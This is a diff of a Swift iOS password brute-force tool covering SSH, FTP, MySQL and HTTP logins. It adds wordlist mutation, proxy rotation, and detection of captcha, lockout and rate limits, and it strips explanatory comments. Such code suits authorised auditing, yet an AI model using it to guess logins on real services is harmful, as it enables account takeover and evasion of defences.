@@ -3,12 +3,13 @@ import Foundation
 import Network
 import Citadel
 import Combine
-import CryptoKit   // YENİ — hassas verileri şifrelemek için
-import Security    // YENİ — şifreleme anahtarını Keychain'de saklamak için
+import CryptoKit
+import Security
 
 enum BruteProtokol: String, CaseIterable, Identifiable {
     case ssh = "SSH"
     case ftp = "FTP"
+    case mysql = "MySQL"
     case httpBasic = "HTTP"
     case httpForm = "HTTP Form"
     var id: String { rawValue }
@@ -16,18 +17,18 @@ enum BruteProtokol: String, CaseIterable, Identifiable {
         switch self {
         case .ssh: return 22
         case .ftp: return 21
-        case .httpBasic: return 80
-        case .httpForm: return 80
+        case .mysql: return 3306
+        case .httpBasic, .httpForm: return 80
         }
     }
+    var proxyDestekli: Bool { self != .ssh }
 }
 
-enum BruteSonucTuru: Hashable {
-    case basarili, hatali, hata, zamanAsimi
-}
+enum BruteSonucTuru: Hashable { case basarili, hatali, hata, zamanAsimi }
 
 enum BruteSoketHata: Error {
-    case baglanamadi, proxyReddetti, zamanAsimi, tcpZamanAsimi, bosYanit, cokBuyukYanit
+    case baglanamadi, proxyReddetti, zamanAsimi, tcpZamanAsimi
+    case bosYanit, cokBuyukYanit, gecersizProxy
 }
 
 struct BruteLogSatiri: Identifiable {
@@ -47,6 +48,18 @@ struct BruteFormAyarlar {
     var basariIfadesi: String = ""
     var otomatikCSRF: Bool = false
     var csrfIpucu: String = "csrf"
+    var captchaIfadesi: String = ""
+    var kilitIfadesi: String = ""
+    var ikiFaktorIfadesi: String = ""
+    var yogunlukIfadesi: String = ""
+    var yonlendirmeBasarili: Bool = false
+    var basariCereziAdi: String = ""
+}
+
+struct FormBaseline {
+    let durum: Int
+    let uzunluk: Int
+    let govde: String
 }
 
 enum BruteDogrulama {
@@ -54,39 +67,25 @@ enum BruteDogrulama {
         guard let p = Int(metin) else { return false }
         return p > 0 && p <= 65535
     }
-
     static func hedefUyarisi(_ hedef: String, protokol: BruteProtokol) -> String? {
         let h = hedef.trimmingCharacters(in: .whitespacesAndNewlines)
         if h.isEmpty { return "Hedef boş olamaz" }
         if protokol == .httpBasic || protokol == .httpForm {
             if !h.lowercased().hasPrefix("http://") && !h.lowercased().hasPrefix("https://") && h.contains("/") {
-                return "Yol (/...) belirttin ama http:// veya https:// ile başlamıyor"
+                return "Yol (/...) var ama http:// veya https:// ile başlamıyor"
             }
             if !h.lowercased().hasPrefix("http://") && !h.lowercased().hasPrefix("https://") {
-                return "Not: sadece IP/host girdin — hedef sayfa kökte değilse tam URL (http://ip/yol) gir"
+                return "Sadece IP/host girdin — sayfa kökte değilse tam URL gir"
             }
         } else {
             if h.contains("://") { return "\(protokol.rawValue) için adres sadece IP/hostname olmalı" }
         }
         return nil
     }
-
     static func hedefListesiAyristir(_ metin: String) -> [String] {
-        metin.split(separator: "\n")
-            .map { $0.trimmingCharacters(in: .whitespaces) }
-            .filter { !$0.isEmpty }
+        metin.split(separator: "\n").map { $0.trimmingCharacters(in: .whitespaces) }.filter { !$0.isEmpty }
     }
-
-    // YENİ — GÜVENLİK SERTLEŞTİRMESİ:
-    // Yapıştırılan metinde görünmeyen kontrol karakterleri (ör. gizli
-    // Unicode boşluklar, terminal kaçış dizileri) host adını bozup
-    // beklenmeyen davranışa yol açabilir. Ayrıca aşırı uzun hedef
-    // listeleri cihazı aşırı yorup uygulamayı kilitleyebilir (bir tür
-    // kendi kendine hizmet-dışı bırakma / DoS). Bu fonksiyon ikisine
-    // karşı da korur. İsteğe bağlıdır — çağıran taraf (UI) kullanmak
-    // istediğinde devreye girer, var olan akışı değiştirmez.
     static let maksHedefSayisi = 200
-
     static func guvenliTemizle(_ hedefler: [String]) -> (temiz: [String], kirpildiMi: Bool) {
         let temizlenmis = hedefler.map { hedef -> String in
             var sonuc = ""
@@ -95,7 +94,6 @@ enum BruteDogrulama {
             }
             return sonuc.trimmingCharacters(in: .whitespaces)
         }.filter { !$0.isEmpty }
-
         if temizlenmis.count > maksHedefSayisi {
             return (Array(temizlenmis.prefix(maksHedefSayisi)), true)
         }
@@ -103,89 +101,54 @@ enum BruteDogrulama {
     }
 }
 
-// MARK: ════════════════════════════════════════════════════════════════
-// MARK: - GÜVENLİK SERTLEŞTİRMESİ: Şifreli Yerel Depolama
-// MARK: ════════════════════════════════════════════════════════════════
-//
-// SORUN: Tarama geçmişi (bulunan kullanıcı adı/şifre çiftleri dahil)
-// önceden UserDefaults içine DÜZ METİN olarak yazılıyordu. UserDefaults
-// verisi, cihaz yedeklendiğinde (iTunes/Finder/iCloud) veya cihaza
-// jailbreak ile erişildiğinde kolayca okunabilir. Bu, bulunan gerçek
-// hesap bilgilerinin (kullanıcı:şifre) sızmasına yol açabilir.
-//
-// ÇÖZÜM: Cihaza özel, rastgele üretilmiş bir AES-256 anahtarını Apple'ın
-// Keychain'inde ("kSecAttrAccessibleAfterFirstUnlockThisDeviceOnly" ile,
-// yani yedeğe dahil edilmez ve sadece bu cihazda kilidi açıldıktan sonra
-// kullanılabilir) saklıyoruz. Tüm hassas kayıtlar bu anahtarla AES-GCM
-// kullanılarak şifrelenip öyle diske yazılıyor.
 enum BruteGuvenliDepo {
     private static let anahtarEtiketi = "com.darktools.brute.sifrelemeAnahtari"
-
-    /// Keychain'den mevcut anahtarı okur; yoksa yeni, rastgele bir
-    /// AES-256 anahtarı üretip Keychain'e kaydeder ve onu döner.
     private static func anahtarAlVeyaOlustur() -> SymmetricKey {
-        if let mevcutVeri = keychainOku() {
-            return SymmetricKey(data: mevcutVeri)
-        }
-        let yeniAnahtar = SymmetricKey(size: .bits256)
-        let veri = yeniAnahtar.withUnsafeBytes { Data($0) }
-        keychainYaz(veri)
-        return yeniAnahtar
+        if let m = keychainOku() { return SymmetricKey(data: m) }
+        let y = SymmetricKey(size: .bits256)
+        keychainYaz(y.withUnsafeBytes { Data($0) })
+        return y
     }
-
     private static func keychainOku() -> Data? {
-        let sorgu: [String: Any] = [
+        let q: [String: Any] = [
             kSecClass as String: kSecClassGenericPassword,
             kSecAttrAccount as String: anahtarEtiketi,
             kSecReturnData as String: true,
             kSecMatchLimit as String: kSecMatchLimitOne
         ]
-        var sonuc: AnyObject?
-        let durum = SecItemCopyMatching(sorgu as CFDictionary, &sonuc)
-        guard durum == errSecSuccess, let veri = sonuc as? Data else { return nil }
-        return veri
+        var s: AnyObject?
+        guard SecItemCopyMatching(q as CFDictionary, &s) == errSecSuccess, let v = s as? Data else { return nil }
+        return v
     }
-
     private static func keychainYaz(_ veri: Data) {
-        let sorgu: [String: Any] = [
+        let silQuery: [String: Any] = [
+            kSecClass as String: kSecClassGenericPassword,
+            kSecAttrAccount as String: anahtarEtiketi
+        ]
+        SecItemDelete(silQuery as CFDictionary)
+        let ekle: [String: Any] = [
             kSecClass as String: kSecClassGenericPassword,
             kSecAttrAccount as String: anahtarEtiketi,
             kSecValueData as String: veri,
             kSecAttrAccessible as String: kSecAttrAccessibleAfterFirstUnlockThisDeviceOnly
         ]
-        // Önce varsa eskisini sil, çakışma hatası almamak için.
-        SecItemDelete(sorgu as CFDictionary)
-        SecItemAdd(sorgu as CFDictionary, nil)
+        SecItemAdd(ekle as CFDictionary, nil)
     }
-
-    /// Keychain'deki şifreleme anahtarını TAMAMEN siler. Bu çağrıldıktan
-    /// sonra o ana kadar şifrelenmiş veriler bir daha asla çözülemez —
-    /// geri dönüşü yoktur. "Tüm verilerimi sil" gibi bir gizlilik
-    /// işlevi için kullanılmalıdır.
     static func anahtariSil() {
-        let sorgu: [String: Any] = [
-            kSecClass as String: kSecClassGenericPassword,
-            kSecAttrAccount as String: anahtarEtiketi
-        ]
-        SecItemDelete(sorgu as CFDictionary)
+        let q: [String: Any] = [kSecClass as String: kSecClassGenericPassword, kSecAttrAccount as String: anahtarEtiketi]
+        SecItemDelete(q as CFDictionary)
     }
-
-    /// Veriyi AES-256-GCM ile şifreler. Başarısız olursa nil döner
-    /// (çağıran taraf buna göre düz-metin yedek yola düşebilir).
     static func sifrele(_ veri: Data) -> Data? {
-        let anahtar = anahtarAlVeyaOlustur()
-        guard let kapsul = try? AES.GCM.seal(veri, using: anahtar) else { return nil }
-        return kapsul.combined
+        let a = anahtarAlVeyaOlustur()
+        guard let k = try? AES.GCM.seal(veri, using: a) else { return nil }
+        return k.combined
     }
-
-    /// Daha önce sifrele(_:) ile şifrelenmiş veriyi çözer. Anahtar
-    /// Keychain'de yoksa (ör. kullanıcı anahtarı sildiyse) nil döner.
     static func cozumle(_ veri: Data) -> Data? {
-        guard let mevcutAnahtarVerisi = keychainOku() else { return nil }
-        let anahtar = SymmetricKey(data: mevcutAnahtarVerisi)
+        guard let k = keychainOku() else { return nil }
+        let a = SymmetricKey(data: k)
         guard let kutu = try? AES.GCM.SealedBox(combined: veri),
-              let cozulmus = try? AES.GCM.open(kutu, using: anahtar) else { return nil }
-        return cozulmus
+              let c = try? AES.GCM.open(kutu, using: a) else { return nil }
+        return c
     }
 }
 
@@ -195,28 +158,22 @@ struct BruteOturum: Codable {
     var protokolHam: String
     var hiz: Int
     var proxyKullan: Bool
-
     private static let anahtar = "brute.sonOturum"
-
-    static func kaydet(_ oturum: BruteOturum) {
-        guard let veri = try? JSONEncoder().encode(oturum) else { return }
-        UserDefaults.standard.set(veri, forKey: anahtar)
+    static func kaydet(_ o: BruteOturum) {
+        guard let v = try? JSONEncoder().encode(o) else { return }
+        UserDefaults.standard.set(v, forKey: anahtar)
     }
-
     static func yukle() -> BruteOturum? {
-        guard let veri = UserDefaults.standard.data(forKey: anahtar) else { return nil }
-        return try? JSONDecoder().decode(BruteOturum.self, from: veri)
+        guard let v = UserDefaults.standard.data(forKey: anahtar) else { return nil }
+        return try? JSONDecoder().decode(BruteOturum.self, from: v)
     }
 }
 
 enum BruteSureBicimi {
-    static func okunabilir(_ saniye: Double) -> String {
-        guard saniye.isFinite, saniye >= 0 else { return "—" }
-        let toplamSn = Int(saniye.rounded())
-        let dk = toplamSn / 60
-        let sn = toplamSn % 60
-        if dk > 0 { return "\(dk) dk \(sn) sn" }
-        return "\(sn) sn"
+    static func okunabilir(_ sn: Double) -> String {
+        guard sn.isFinite, sn >= 0 else { return "—" }
+        let t = Int(sn.rounded()); let dk = t / 60; let s = t % 60
+        return dk > 0 ? "\(dk) dk \(s) sn" : "\(s) sn"
     }
 }
 
@@ -224,66 +181,50 @@ enum BruteSiralama {
     static func akilliSirala(kullanicilar: [String], sifreler: [String], protokol: BruteProtokol) -> [(String, String)] {
         var sonuc: [(String, String)] = []
         var eklenmis = Set<String>()
-        let kullaniciSeti = Set(kullanicilar)
-        let sifreSeti = Set(sifreler)
-
+        let ku = Set(kullanicilar), sf = Set(sifreler)
         func ekle(_ u: String, _ p: String) {
-            guard kullaniciSeti.contains(u), sifreSeti.contains(p) else { return }
-            let anahtar = "\(u)\u{1}\(p)"
-            guard !eklenmis.contains(anahtar) else { return }
-            eklenmis.insert(anahtar)
-            sonuc.append((u, p))
+            guard ku.contains(u), sf.contains(p) else { return }
+            let a = "\(u)\u{1}\(p)"; guard !eklenmis.contains(a) else { return }
+            eklenmis.insert(a); sonuc.append((u, p))
         }
-
         for (u, p) in BruteWordlist.protokoleOzelCiftler(protokol) { ekle(u, p) }
         for u in kullanicilar { ekle(u, u) }
-        for u in kullanicilar { for p in BruteWordlist.yaygınSifreler.prefix(5) { ekle(u, p) } }
+        for u in kullanicilar { for p in BruteWordlist.yayginSifreler.prefix(5) { ekle(u, p) } }
         for u in kullanicilar { for p in sifreler { ekle(u, p) } }
         return sonuc
     }
 }
 
-// YENİ: Küçük bir şifre listesinden akıllı varyasyonlar türetir.
 enum BruteMutasyon {
-    static let yaygınEkler = ["1", "12", "123", "1234", "!", "01", "99", "2023", "2024", "2025", "2026"]
-
+    static let yayginEkler = ["1", "12", "123", "1234", "!", "01", "99", "2023", "2024", "2025", "2026"]
     static func turet(_ sifreler: [String], maksToplam: Int = 3000) -> [String] {
-        var sonuc = Set<String>()
-        for s in sifreler {
-            guard !s.isEmpty else { continue }
-            sonuc.insert(s)
-            sonuc.insert(ilkHarfBuyuk(s))
-            sonuc.insert(s.lowercased())
-            sonuc.insert(s.uppercased())
-            sonuc.insert(leetCevir(s))
-            sonuc.insert(leetCevir(ilkHarfBuyuk(s)))
-            for ek in yaygınEkler {
-                sonuc.insert(s + ek)
-                sonuc.insert(ilkHarfBuyuk(s) + ek)
-            }
-            if sonuc.count > maksToplam { break }
+        var s = Set<String>()
+        for x in sifreler {
+            guard !x.isEmpty else { continue }
+            s.insert(x); s.insert(ilk(x)); s.insert(x.lowercased()); s.insert(x.uppercased())
+            s.insert(leet(x)); s.insert(leet(ilk(x)))
+            for e in yayginEkler { s.insert(x + e); s.insert(ilk(x) + e) }
+            if s.count > maksToplam { break }
         }
-        return Array(sonuc.prefix(maksToplam))
+        return Array(s.prefix(maksToplam))
     }
-
-    private static func ilkHarfBuyuk(_ s: String) -> String {
-        guard let ilk = s.first else { return s }
-        return ilk.uppercased() + s.dropFirst()
+    private static func ilk(_ s: String) -> String {
+        guard let f = s.first else { return s }
+        return f.uppercased() + s.dropFirst()
     }
-
-    private static func leetCevir(_ s: String) -> String {
-        var sonuc = ""
-        for ch in s {
-            switch ch {
-            case "a", "A": sonuc.append("@")
-            case "o", "O": sonuc.append("0")
-            case "i", "I": sonuc.append("1")
-            case "e", "E": sonuc.append("3")
-            case "s", "S": sonuc.append("$")
-            default: sonuc.append(ch)
+    private static func leet(_ s: String) -> String {
+        var r = ""
+        for c in s {
+            switch c {
+            case "a", "A": r.append("@")
+            case "o", "O": r.append("0")
+            case "i", "I": r.append("1")
+            case "e", "E": r.append("3")
+            case "s", "S": r.append("$")
+            default: r.append(c)
             }
         }
-        return sonuc
+        return r
     }
 }
 
@@ -298,201 +239,125 @@ struct BruteGecmisKaydi: Codable, Identifiable {
 }
 
 enum BruteGecmis {
-    // YENİ: Artık şifreli sürüm başka bir anahtar adı altında saklanıyor.
-    // Eski düz-metin kayıtlar "eskiDuzMetinAnahtar" altında kalmaya devam
-    // eder ama bir dahaki kaydet() çağrısında otomatik olarak şifreli
-    // hale göç ettirilip eski düz-metin kopyası silinir.
     private static let anahtar = "brute.gecmis.sifreli"
-    private static let eskiDuzMetinAnahtar = "brute.gecmis"
-    private static let maksKayit = 30
+    private static let eskiDuzMetin = "brute.gecmis"
+    private static let maks = 30
 
-    static func kaydet(_ kayit: BruteGecmisKaydi) {
-        var liste = hepsi()
-        liste.insert(kayit, at: 0)
-        if liste.count > maksKayit { liste = Array(liste.prefix(maksKayit)) }
-        guard let veri = try? JSONEncoder().encode(liste) else { return }
-
-        if let sifreliVeri = BruteGuvenliDepo.sifrele(veri) {
-            UserDefaults.standard.set(sifreliVeri, forKey: anahtar)
-            // Şifreli sürüm başarıyla yazıldı — artık eski düz-metin
-            // kopyaya ihtiyaç yok, hassas veriyi diskte bırakmayalım.
-            UserDefaults.standard.removeObject(forKey: eskiDuzMetinAnahtar)
+    static func kaydet(_ k: BruteGecmisKaydi) {
+        var l = hepsi(); l.insert(k, at: 0)
+        if l.count > maks { l = Array(l.prefix(maks)) }
+        guard let veri = try? JSONEncoder().encode(l) else { return }
+        if let sifreli = BruteGuvenliDepo.sifrele(veri) {
+            UserDefaults.standard.set(sifreli, forKey: anahtar)
+            UserDefaults.standard.removeObject(forKey: eskiDuzMetin)
         } else {
-            // Şifreleme son derece nadir bir durumda başarısız olursa
-            // (ör. Keychain erişilemez), veriyi tamamen kaybetmemek için
-            // düz metne geri düşülür. Bu bir güvenlik ödünüdür ama
-            // kullanıcının taramasını kaybetmesinden daha iyidir.
-            UserDefaults.standard.set(veri, forKey: eskiDuzMetinAnahtar)
+            UserDefaults.standard.set(veri, forKey: eskiDuzMetin)
+            UserDefaults.standard.removeObject(forKey: anahtar)
         }
     }
-
     static func hepsi() -> [BruteGecmisKaydi] {
-        if let sifreliVeri = UserDefaults.standard.data(forKey: anahtar),
-           let cozulmusVeri = BruteGuvenliDepo.cozumle(sifreliVeri),
-           let liste = try? JSONDecoder().decode([BruteGecmisKaydi].self, from: cozulmusVeri) {
-            return liste
-        }
-        // Göç yolu: uygulamanın önceki (şifrelemesiz) sürümünden kalan
-        // veri varsa onu oku — bir sonraki kaydet() çağrısı bunu otomatik
-        // olarak şifreli hale getirip düz-metin kopyayı silecek.
-        if let eskiVeri = UserDefaults.standard.data(forKey: eskiDuzMetinAnahtar),
-           let liste = try? JSONDecoder().decode([BruteGecmisKaydi].self, from: eskiVeri) {
-            return liste
-        }
+        if let s = UserDefaults.standard.data(forKey: anahtar),
+           let c = BruteGuvenliDepo.cozumle(s),
+           let l = try? JSONDecoder().decode([BruteGecmisKaydi].self, from: c) { return l }
+        if let d = UserDefaults.standard.data(forKey: eskiDuzMetin),
+           let l = try? JSONDecoder().decode([BruteGecmisKaydi].self, from: d) { return l }
         return []
     }
-
     static func temizle() {
         UserDefaults.standard.removeObject(forKey: anahtar)
-        UserDefaults.standard.removeObject(forKey: eskiDuzMetinAnahtar)
+        UserDefaults.standard.removeObject(forKey: eskiDuzMetin)
     }
-
-    /// YENİ: Geçmiş kayıtlarının yanı sıra Keychain'deki şifreleme
-    /// anahtarını da tamamen siler — geri dönüşü olmayan, tam bir
-    /// gizlilik/sıfırlama işlemidir.
-    static func tamamenSil() {
-        temizle()
-        BruteGuvenliDepo.anahtariSil()
-    }
+    static func tamamenSil() { temizle(); BruteGuvenliDepo.anahtariSil() }
 }
 
-// YENİ: Belirli bir süre sonra varsayılan değer dönen, genel amaçlı
-// zaman aşımı sarmalayıcısı (banner alma gibi BruteMotor dışı işler için).
 enum BruteZamanAsimi {
-    static func calistir<T>(_ saniye: Double, varsayilan: T, _ islem: @escaping () async -> T) async -> T {
-        await withTaskGroup(of: T.self) { grup in
-            grup.addTask { await islem() }
-            grup.addTask {
-                try? await Task.sleep(nanoseconds: UInt64(saniye * 1_000_000_000))
+    static func calistir<T>(_ sn: Double, varsayilan: T, _ islem: @escaping () async -> T) async -> T {
+        await withTaskGroup(of: T.self) { g in
+            g.addTask { await islem() }
+            g.addTask {
+                try? await Task.sleep(nanoseconds: UInt64(sn * 1_000_000_000))
                 return varsayilan
             }
-            let sonuc = await grup.next()!
-            grup.cancelAll()
-            return sonuc
+            var s = varsayilan
+            for await r in g { s = r; g.cancelAll(); break }
+            return s
         }
     }
 }
 
-// MARK: ════════════════════════════════════════════════════════════════
-// MARK: - GÜVENLİK SERTLEŞTİRMESİ: SSRF / Dahili Ağ Uyarısı
-// MARK: ════════════════════════════════════════════════════════════════
-//
-// Bu tür bir araçta kullanıcı yanlışlıkla (ya da kötü niyetli bir
-// kopyala-yapıştır yüzünden) localhost, özel/dahili bir IP aralığını
-// veya bulut sağlayıcıların "metadata" uç noktasını (SSRF saldırılarında
-// sıkça istismar edilen 169.254.169.254 gibi) hedef olarak girebilir.
-// Bu fonksiyon böyle bir durumu ENGELLEMEZ (kullanıcı kendi yerel
-// ağındaki bir cihazı meşru şekilde test ediyor olabilir) ama açıkça
-// UYARIR, böylece kullanıcı "bu gerçekten istediğim hedef mi?" diye bir
-// kez daha düşünür.
 enum BruteAgGuvenligi {
     static func hassasHedefUyarisi(_ hostVeyaIP: String) -> String? {
         var h = hostVeyaIP
-        if let aralikHttp = h.range(of: "://") {
-            h = String(h[aralikHttp.upperBound...])
+        if let r = h.range(of: "://") { h = String(h[r.upperBound...]) }
+        var sadeceHost = h
+        if sadeceHost.hasPrefix("[") {
+            if let k = sadeceHost.firstIndex(of: "]") {
+                sadeceHost = String(sadeceHost[sadeceHost.index(after: sadeceHost.startIndex)..<k])
+            }
+        } else {
+            sadeceHost = sadeceHost.split(separator: "/").first.map(String.init) ?? sadeceHost
+            sadeceHost = sadeceHost.split(separator: ":").first.map(String.init) ?? sadeceHost
         }
-        let sadeceHost = h.split(separator: "/").first.map(String.init) ?? h
-        let sadeceHostPortsuz = sadeceHost.split(separator: ":").first.map(String.init) ?? sadeceHost
-
-        if sadeceHostPortsuz == "169.254.169.254" {
-            return "Bu adres bulut sağlayıcı (AWS/GCP/Azure) metadata servisidir — gerçekten hedeflemek istediğinden emin ol."
-        }
-        if sadeceHostPortsuz == "localhost" || sadeceHostPortsuz == "127.0.0.1" || sadeceHostPortsuz == "::1" {
-            return "Bu adres bu cihazın kendisi (localhost) — kasıtlı değilse hedefi kontrol et."
-        }
-        let parcalar = sadeceHostPortsuz.split(separator: ".").compactMap { Int($0) }
-        if parcalar.count == 4 {
-            let a = parcalar[0], b = parcalar[1]
-            if a == 10 { return "Bu özel/dahili bir ağ adresi (10.0.0.0/8) — kendi ağın değilse dikkatli ol." }
-            if a == 172, (16...31).contains(b) { return "Bu özel/dahili bir ağ adresi (172.16.0.0/12) — kendi ağın değilse dikkatli ol." }
-            if a == 192, b == 168 { return "Bu özel/dahili bir ağ adresi (192.168.0.0/16) — kendi ağın değilse dikkatli ol." }
-            if a == 169, b == 254 { return "Bu bağlantı-yerel (link-local) bir adres — genelde kasıtlı hedeflenmez." }
+        if sadeceHost == "::1" { return "IPv6 localhost — kasıtlı mı?" }
+        if sadeceHost == "169.254.169.254" { return "Bulut metadata (SSRF) — emin misin?" }
+        if sadeceHost == "localhost" || sadeceHost == "127.0.0.1" { return "Bu cihazın kendisi" }
+        let p = sadeceHost.split(separator: ".").compactMap { Int($0) }
+        if p.count == 4 {
+            let a = p[0], b = p[1]
+            if a == 10 { return "Özel ağ (10.0.0.0/8)" }
+            if a == 172, (16...31).contains(b) { return "Özel ağ (172.16.0.0/12)" }
+            if a == 192, b == 168 { return "Özel ağ (192.168.0.0/16)" }
+            if a == 169, b == 254 { return "Link-local" }
         }
         return nil
     }
 }
 
-// YENİ: Taramayı başlatmadan önce yaygın hataları yakalayan ön kontrol.
-enum BruteOnKontrolSonucu {
-    case gecerli
-    case uyari(String)
-    case hata(String)
-}
+enum BruteOnKontrolSonucu { case gecerli, uyari(String), hata(String) }
 
 enum BruteAyarDogrulayici {
-    /// Boş liste, geçersiz port, mükerrer hedef, bozuk proxy formatı gibi
-    /// hataları tarama başlamadan ÖNCE yakalar. Böylece kullanıcı taramayı
-    /// başlatıp "neden hiç sonuç gelmiyor" diye beklemek yerine, sorunu
-    /// başlamadan görür.
     static func kontrolEt(
-        hedefler: [String],
-        protokol: BruteProtokol,
-        portMetni: String,
-        kullanicilar: [String],
-        sifreler: [String],
-        proxyListesi: [String],
-        proxyKullan: Bool
+        hedefler: [String], protokol: BruteProtokol, portMetni: String,
+        kullanicilar: [String], sifreler: [String],
+        proxyListesi: [String], proxyKullan: Bool
     ) -> [BruteOnKontrolSonucu] {
-        var sonuclar: [BruteOnKontrolSonucu] = []
-
-        if hedefler.isEmpty {
-            sonuclar.append(.hata("En az bir hedef girmelisin."))
-        }
-        var gorulenHedefler = Set<String>()
+        var s: [BruteOnKontrolSonucu] = []
+        if hedefler.isEmpty { s.append(.hata("En az bir hedef girmelisin.")) }
+        var g = Set<String>()
         for h in hedefler {
-            if gorulenHedefler.contains(h) {
-                sonuclar.append(.uyari("'\(h)' hedefi listede birden fazla kez var, tekrarlar atlanacak."))
-            }
-            gorulenHedefler.insert(h)
-            if let uyari = BruteDogrulama.hedefUyarisi(h, protokol: protokol) {
-                sonuclar.append(.uyari("\(h): \(uyari)"))
-            }
-            // YENİ — GÜVENLİK SERTLEŞTİRMESİ: dahili ağ / metadata uyarısı
-            if let agUyarisi = BruteAgGuvenligi.hassasHedefUyarisi(h) {
-                sonuclar.append(.uyari("\(h): \(agUyarisi)"))
-            }
+            if g.contains(h) { s.append(.uyari("'\(h)' mükerrer, tekrarlar atlanacak.")) }
+            g.insert(h)
+            if let u = BruteDogrulama.hedefUyarisi(h, protokol: protokol) { s.append(.uyari("\(h): \(u)")) }
+            if let a = BruteAgGuvenligi.hassasHedefUyarisi(h) { s.append(.uyari("\(h): \(a)")) }
         }
-
-        if !BruteDogrulama.gecerliPort(portMetni) {
-            sonuclar.append(.hata("Port geçersiz: '\(portMetni)' — 1-65535 arası bir sayı olmalı."))
-        }
-
-        if kullanicilar.isEmpty {
-            sonuclar.append(.hata("Kullanıcı adı listesi boş."))
-        }
-        if sifreler.isEmpty {
-            sonuclar.append(.hata("Şifre listesi boş."))
-        }
-
-        let toplamKombinasyon = kullanicilar.count * sifreler.count * max(hedefler.count, 1)
-        if toplamKombinasyon > 50_000 {
-            sonuclar.append(.uyari("Toplam kombinasyon çok yüksek (\(toplamKombinasyon)) — tarama uzun sürebilir, listeleri daraltmayı düşün."))
-        }
-
+        if !BruteDogrulama.gecerliPort(portMetni) { s.append(.hata("Port geçersiz.")) }
+        if kullanicilar.isEmpty { s.append(.hata("Kullanıcı listesi boş.")) }
+        if sifreler.isEmpty { s.append(.hata("Şifre listesi boş.")) }
+        let top = kullanicilar.count * sifreler.count * max(hedefler.count, 1)
+        if top > 50_000 { s.append(.uyari("Toplam \(top) kombinasyon — uzun sürebilir.")) }
         if proxyKullan {
-            if protokol == .ssh {
-                sonuclar.append(.uyari("SSH için proxy desteklenmiyor — proxy ayarı bu taramada yok sayılacak."))
-            } else if protokol == .ftp {
-                if proxyListesi.isEmpty {
-                    sonuclar.append(.uyari("Proxy kullan açık ama proxy listesi boş — tüm denemeler atlanacak."))
-                } else {
-                    for p in proxyListesi {
-                        let parcalar = p.split(separator: ":")
-                        guard parcalar.count == 2, let port = Int(parcalar[1]), port > 0, port <= 65535 else {
-                            sonuclar.append(.hata("Geçersiz proxy formatı: '\(p)' — 'ip:port' şeklinde olmalı."))
-                            continue
-                        }
+            if !protokol.proxyDestekli {
+                s.append(.uyari("\(protokol.rawValue) için proxy desteklenmiyor — yok sayılacak."))
+            }
+            if proxyListesi.isEmpty {
+                s.append(.uyari("Proxy açık ama liste boş — tüm denemeler atlanacak."))
+            } else {
+                for p in proxyListesi {
+                    let x = p.split(separator: ":")
+                    guard x.count == 2, let pt = Int(x[1]), pt > 0, pt <= 65535 else {
+                        s.append(.hata("Geçersiz proxy: '\(p)'")); continue
                     }
                 }
             }
+            if protokol == .httpBasic || protokol == .httpForm {
+                s.append(.uyari("HTTP/HTTPS için proxy'nin HTTP proxy olması gerekir (iOS kısıtı); FTP/MySQL için SOCKS5."))
+            }
         }
-
-        if sonuclar.isEmpty { sonuclar.append(.gecerli) }
-        return sonuclar
+        if s.isEmpty { s.append(.gecerli) }
+        return s
     }
-
-    static func engelleyiciHataVarMi(_ sonuclar: [BruteOnKontrolSonucu]) -> Bool {
-        sonuclar.contains { if case .hata = $0 { return true }; return false }
+    static func engelleyiciHataVarMi(_ s: [BruteOnKontrolSonucu]) -> Bool {
+        s.contains { if case .hata = $0 { return true }; return false }
     }
 }
 
@@ -505,54 +370,40 @@ final class BruteMotor: ObservableObject {
     @Published var toplam = 0
     @Published var durum = "Hazır"
     @Published var uyari: String? = nil
-    @Published var duraklatildi = false   // YENİ
+    @Published var duraklatildi = false
 
     private var durdurmaIstegi = false
     private let maksDeneme = 20_000
     private let proxyMaksBasarisiz = 3
     private var proxyBasarisizSayisi: [String: Int] = [:]
     private var oluProxyler: Set<String> = []
-    private var ardArdaEngellemeSayaci = 0
+    private var ardArdaEngelleme = 0
     private let ardArdaEngellemeEsigi = 6
-    private var devamEtContinuation: CheckedContinuation<Void, Never>?   // YENİ
+    private var devamEtContinuation: CheckedContinuation<Void, Never>?
 
     func durdur() {
         durdurmaIstegi = true
         durum = "Durduruluyor…"
-        // YENİ: Duraklatılmış haldeyken "durdur" denirse, bekleyen
-        // devamEt() continuation'ını da uyandır — yoksa döngü sonsuza
-        // kadar askıda kalır.
         if duraklatildi {
             duraklatildi = false
-            devamEtContinuation?.resume()
-            devamEtContinuation = nil
+            devamEtContinuation?.resume(); devamEtContinuation = nil
         }
     }
-
-    // YENİ: Duraklat / Devam Et
     func duraklat() {
         guard calisiyor, !duraklatildi else { return }
-        duraklatildi = true
-        durum = "Duraklatıldı (\(denenen)/\(toplam))"
+        duraklatildi = true; durum = "Duraklatıldı (\(denenen)/\(toplam))"
     }
-
     func devamEt() {
         guard duraklatildi else { return }
-        duraklatildi = false
-        durum = "Çalışıyor…"
-        devamEtContinuation?.resume()
-        devamEtContinuation = nil
+        duraklatildi = false; durum = "Çalışıyor…"
+        devamEtContinuation?.resume(); devamEtContinuation = nil
     }
-
     private func duraklamayiBekle() async {
         guard duraklatildi else { return }
-        await withCheckedContinuation { cont in
-            devamEtContinuation = cont
-        }
+        await withCheckedContinuation { c in devamEtContinuation = c }
     }
-
-    private func hizAyari(_ seviye: Int) -> (esZamanli: Int, gecikmeMs: Int, zamanAsimiSn: Double) {
-        switch seviye {
+    private func hizAyari(_ s: Int) -> (esZamanli: Int, gecikmeMs: Int, zamanAsimiSn: Double) {
+        switch s {
         case 1: return (1, 1200, 10)
         case 2: return (2, 700, 8)
         case 3: return (3, 300, 6)
@@ -560,139 +411,106 @@ final class BruteMotor: ObservableObject {
         default: return (8, 0, 4)
         }
     }
-
-    private func sirasizTekillestir(_ liste: [String]) -> [String] {
-        var gorulen = Set<String>()
-        var sonuc: [String] = []
-        for e in liste where !gorulen.contains(e) {
-            gorulen.insert(e)
-            sonuc.append(e)
-        }
-        return sonuc
+    private func sirasizTekillestir(_ l: [String]) -> [String] {
+        var g = Set<String>(); var s: [String] = []
+        for e in l where !g.contains(e) { g.insert(e); s.append(e) }
+        return s
     }
-
-    // YENİ: Son 15 denemedeki hata oranına göre gecikmeyi otomatik artırır.
-    // Kullanıcı manuel müdahale etmeden tarama kendini yavaşlatır.
     private func uyarlamaliGecikmeCarpani() -> Double {
-        let pencere = loglar.suffix(15)
-        guard pencere.count >= 8 else { return 1.0 }
-        let hataSayisi = pencere.filter { $0.tur == .hata || $0.tur == .zamanAsimi }.count
